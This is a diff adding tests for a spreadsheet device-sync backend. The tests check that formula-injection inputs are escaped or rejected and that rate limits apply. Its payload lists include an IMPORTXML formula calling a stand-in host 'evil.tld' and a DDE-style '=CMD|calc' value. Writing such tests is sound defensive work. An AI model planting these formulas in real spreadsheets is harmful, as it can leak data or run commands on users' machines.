@@ -419,9 +419,286 @@ async function testWebPrintUrlGuardAndTickets() {
   console.log("✅ Web print URL allowlist & print_ticket tests passed");
 }
 
+function createMockExternalSheet(name, initialRows = []) {
+  const rows = initialRows.map((r) => r.slice());
+  return {
+    rows,
+    getName: () => name,
+    getLastRow: () => rows.length,
+    getLastColumn: () => rows.reduce((m, r) => Math.max(m, r.length), 0),
+    getRange: (r, c, numRows = 1, numCols = 1) => ({
+      getValues: () => {
+        const out = [];
+        for (let i = 0; i < numRows; i++) {
+          const src = rows[r - 1 + i] || [];
+          const line = [];
+          for (let j = 0; j < numCols; j++) {
+            line.push(src[c - 1 + j] !== undefined ? src[c - 1 + j] : "");
+          }
+          out.push(line);
+        }
+        return out;
+      },
+      setValue: (val) => {
+        const rowIdx = r - 1;
+        while (rows.length <= rowIdx) rows.push([]);
+        rows[rowIdx][c - 1] = val;
+      },
+      clearContent: () => {
+        for (let i = 0; i < numRows; i++) {
+          const rowIdx = r - 1 + i;
+          if (!rows[rowIdx]) continue;
+          for (let j = 0; j < numCols; j++) rows[rowIdx][c - 1 + j] = "";
+        }
+      },
+    }),
+  };
+}
+
+function loadGasExternalSyncSandbox({ config, devicesRows, initialCache = {} } = {}) {
+  const code = fs.readFileSync(CODE_GS_PATH, "utf8");
+  const cacheStore = { ...initialCache };
+  const cacheTtls = {};
+  const metrics = { lockAcquired: 0, openByIdCalls: 0, flushCalls: 0 };
+  const extTabs = {
+    DuAnA: createMockExternalSheet("DuAnA", [["STT", "IOT", "ANYDESK", "MAC", "ICS"]]),
+    DuAnServer: createMockExternalSheet("DuAnServer", [["STT", "IOT", "ANYDESK", "MAC", "ICS"]]),
+  };
+  const devicesSheet = devicesRows
+    ? createMockExternalSheet("Devices", [["mac", "anydesk_id", "project"], ...devicesRows])
+    : null;
+  const propsStore = {
+    SGL_EXTERNAL_SHEET_CONFIG_V1: JSON.stringify(Object.assign({
+      enabled: true,
+      spreadsheet_id: "1234567890123456789012345",
+      sheet_name: "DuAnA",
+      col_iot: "B",
+      col_anydesk: "C",
+      col_mac: "D",
+      col_ics: "E",
+      start_row: 2,
+    }, config || {})),
+  };
+
+  const sandbox = {
+    console,
+    Logger: { log: () => {} },
+    LockService: {
+      getScriptLock: () => ({
+        tryLock: () => {
+          metrics.lockAcquired++;
+          return true;
+        },
+        waitLock: () => {
+          metrics.lockAcquired++;
+        },
+        releaseLock: () => {},
+      }),
+    },
+    CacheService: {
+      getScriptCache: () => ({
+        get: (k) => (Object.prototype.hasOwnProperty.call(cacheStore, k) ? cacheStore[k] : null),
+        put: (k, v, ttl) => {
+          cacheStore[k] = String(v);
+          cacheTtls[k] = ttl;
+        },
+        remove: (k) => { delete cacheStore[k]; },
+      }),
+    },
+    PropertiesService: {
+      getScriptProperties: () => ({
+        getProperty: (k) => (Object.prototype.hasOwnProperty.call(propsStore, k) ? propsStore[k] : ""),
+        setProperty: (k, v) => { propsStore[k] = String(v); },
+      }),
+    },
+    SpreadsheetApp: {
+      getActiveSpreadsheet: () => ({
+        getSheetByName: (n) => (n === "Devices" ? devicesSheet : null),
+      }),
+      openById: () => {
+        metrics.openByIdCalls++;
+        return {
+          getSheetByName: (n) => extTabs[n] || null,
+          getSheets: () => [extTabs.DuAnA],
+        };
+      },
+      flush: () => {
+        metrics.flushCalls++;
+      },
+    },
+    Utilities: {
+      DigestAlgorithm: { SHA_256: "SHA_256" },
+      Charset: { UTF_8: "UTF_8" },
+      computeDigest: (_alg, str) => Array.from(crypto.createHash("sha256").update(String(str), "utf8").digest()),
+    },
+  };
+  vm.createContext(sandbox);
+  vm.runInContext(code, sandbox, { filename: "Code.gs" });
+  return { sandbox, extTabs, metrics, cacheStore, cacheTtls };
+}
+
+function testGasExternalSheetFormulaSanitization() {
+  const formulas = [
+    '=IMPORTXML("https://evil.tld","//a")',
+    "+1+1",
+    "-cmd",
+    "@SUM(A1)",
+  ];
+
+  // 1. trySyncDeviceToExternalSheet sanitizes iot_id & mac_ics
+  {
+    const { sandbox, extTabs } = loadGasExternalSyncSandbox();
+    formulas.forEach((payload, i) => {
+      const mac = `AA000000000${i}`;
+      const res = sandbox.trySyncDeviceToExternalSheet({
+        mac,
+        anydesk_id: String(123456780 + i),
+        iot_id: payload,
+        mac_ics: payload,
+        project: "DuAnA",
+      }, true);
+      assert.equal(res.synced, true);
+      const row = extTabs.DuAnA.rows[1 + i];
+      assert.equal(row[1], "'" + payload, `trySyncDeviceToExternalSheet must escape iot_id ${payload}`);
+      assert.equal(row[4], "'" + payload, `trySyncDeviceToExternalSheet must escape mac_ics ${payload}`);
+    });
+  }
+
+  // 2. syncDevicesBatchToExternalSheet sanitizes formula strings in iot_id & mac_ics
+  {
+    const { sandbox, extTabs } = loadGasExternalSyncSandbox();
+    const res = sandbox.syncDevicesBatchToExternalSheet(
+      formulas.map((payload, i) => ({
+        mac: `BB000000000${i}`,
+        anydesk_id: String(223456780 + i),
+        iot_id: payload,
+        mac_ics: payload,
+        project: "DuAnA",
+      })),
+      true
+    );
+    assert.equal(res.synced, formulas.length);
+    formulas.forEach((payload, i) => {
+      const row = extTabs.DuAnA.rows[1 + i];
+      assert.equal(row[1], "'" + payload, `syncDevicesBatchToExternalSheet must escape iot_id ${payload}`);
+      assert.equal(row[4], "'" + payload, `syncDevicesBatchToExternalSheet must escape mac_ics ${payload}`);
+    });
+  }
+
+  console.log("✅ GAS external sheet formula sanitization tests passed");
+}
+
+function testGasHandleBoxExternalSyncHardening() {
+  // 1. Rejects invalid/formula inputs before acquiring lock or opening external sheet
+  {
+    const { sandbox, metrics, cacheStore } = loadGasExternalSyncSandbox();
+    const invalidCases = [
+      { mac: "AABBCCDDEEFF", iot_id: '=IMPORTXML("https://evil.tld","//a")' },
+      { mac: "AABBCCDDEEFF", iot_id: "+1+1" },
+      { mac: "AABBCCDDEEFF", iot_id: "-cmd" },
+      { mac: "AABBCCDDEEFF", mac_ics: "not-hex!!" },
+      { mac: "AABBCCDDEEFF", anydesk_id: "abc" },
+      { mac: "AABBCCDDEEFF", project: "=CMD|calc" },
+      { mac: "AABBCCDDEEFF", project: "P".repeat(101) },
+    ];
+    for (const tc of invalidCases) {
+      const res = sandbox.handleBoxExternalSync(tc);
+      assert.equal(res.status, "error", `Expected rejection for ${JSON.stringify(tc)}`);
+      assert.equal(res.code, "INVALID_INPUT", `Expected INVALID_INPUT for ${JSON.stringify(tc)}`);
+    }
+    assert.equal(metrics.lockAcquired, 0, "Invalid inputs must fail fast before ScriptLock");
+    assert.equal(metrics.openByIdCalls, 0, "Invalid inputs must never open external spreadsheet");
+    assert.equal(Object.keys(cacheStore).length, 0, "Invalid inputs must not consume rate limit");
+  }
+
+  // 2. Accepts valid payload (including when Devices sheet has no row yet under DASHBOARD_ONLY_SHEET_MODE)
+  {
+    const { sandbox, extTabs } = loadGasExternalSyncSandbox({ config: { sheet_name: "" } });
+    const res = sandbox.handleBoxExternalSync({
+      mac: "AABBCCDDEEFF",
+      anydesk_id: "123456789",
+      iot_id: "11250",
+      mac_ics: "c760e8d4b13baab2",
+      project: "DuAnA",
+    });
+    assert.equal(res.status, "ok");
+    assert.equal(res.mac, "AABBCCDDEEFF");
+    assert.equal(res.external_sync.synced, true);
+    assert.equal(res.external_sync.sheet_name, "DuAnA");
+    assert.deepEqual(extTabs.DuAnA.rows[1].slice(1, 5), ["11250", "123456789", "AABBCCDDEEFF", "c760e8d4b13baab2"]);
+  }
+
+  // 3. Prefers server-trusted project from Devices sheet over caller-supplied project
+  {
+    const { sandbox, extTabs } = loadGasExternalSyncSandbox({
+      config: { sheet_name: "" },
+      devicesRows: [
+        ["AABBCCDDEEFF", "123456789", "DuAnServer"],
+        ["112233445566", "987654321", "Kho thiết bị"],
+      ],
+    });
+    const rKnown = sandbox.handleBoxExternalSync({
+      mac: "AABBCCDDEEFF",
+      anydesk_id: "123456789",
+      iot_id: "11250",
+      mac_ics: "c760e8d4b13baab2",
+      project: "DuAnA",
+    });
+    assert.equal(rKnown.status, "ok");
+    assert.equal(rKnown.external_sync.sheet_name, "DuAnServer");
+    assert.equal(extTabs.DuAnServer.rows.length, 2);
+    assert.equal(extTabs.DuAnA.rows.length, 1);
+
+    const rWarehouse = sandbox.handleBoxExternalSync({
+      mac: "112233445566",
+      anydesk_id: "987654321",
+      iot_id: "11251",
+      project: "DuAnA",
+    });
+    assert.equal(rWarehouse.status, "ok");
+    assert.equal(rWarehouse.external_sync.sheet_name, "DuAnA");
+    assert.equal(extTabs.DuAnA.rows.length, 2);
+  }
+
+  // 4. Per-MAC rate limit (5 req/min/MAC, 6th returns RATE_LIMITED) + global 120 req/min
+  {
+    const { sandbox, cacheTtls } = loadGasExternalSyncSandbox();
+    const payload = {
+      mac: "AABBCCDDEEFF",
+      anydesk_id: "123456789",
+      iot_id: "11250",
+      mac_ics: "c760e8d4b13baab2",
+      project: "DuAnA",
+    };
+    for (let i = 1; i <= 5; i++) {
+      const ok = sandbox.handleBoxExternalSync(payload);
+      assert.equal(ok.status, "ok", `Call ${i} within per-MAC limit should succeed`);
+    }
+    const sixth = sandbox.handleBoxExternalSync(payload);
+    assert.equal(sixth.status, "error");
+    assert.equal(sixth.code, "RATE_LIMITED");
+    assert.equal(cacheTtls["sgl_box_ext_sync_mac_v1_AABBCCDDEEFF"], 60);
+    assert.equal(cacheTtls["sgl_box_ext_sync_rate_v1"], 60);
+
+    const otherMac = sandbox.handleBoxExternalSync({ ...payload, mac: "DDEEFF001122" });
+    assert.equal(otherMac.status, "ok", "Different MAC must have its own per-MAC bucket");
+
+    const { sandbox: sbGlobal } = loadGasExternalSyncSandbox({
+      initialCache: { sgl_box_ext_sync_rate_v1: "120" },
+    });
+    const overGlobal = sbGlobal.handleBoxExternalSync({ ...payload, mac: "001122334455" });
+    assert.equal(overGlobal.status, "error");
+    assert.equal(overGlobal.code, "RATE_LIMITED");
+  }
+
+  console.log("✅ GAS handleBoxExternalSync hardening tests passed");
+}
+
 testSqlInvariants("backend/supabase_schema.sql", SQL_PATH);
 testSqlInvariants("migration 20270102070100", MIG_PATH);
 testSqlRegexEquivalence();
 console.log("✅ SQL & migration print_ticket/URL-guard invariants passed");
 testGasHandleSaveTemplateUrlGuard();
+testGasExternalSheetFormulaSanitization();
+testGasHandleBoxExternalSyncHardening();
 await testWebPrintUrlGuardAndTickets();
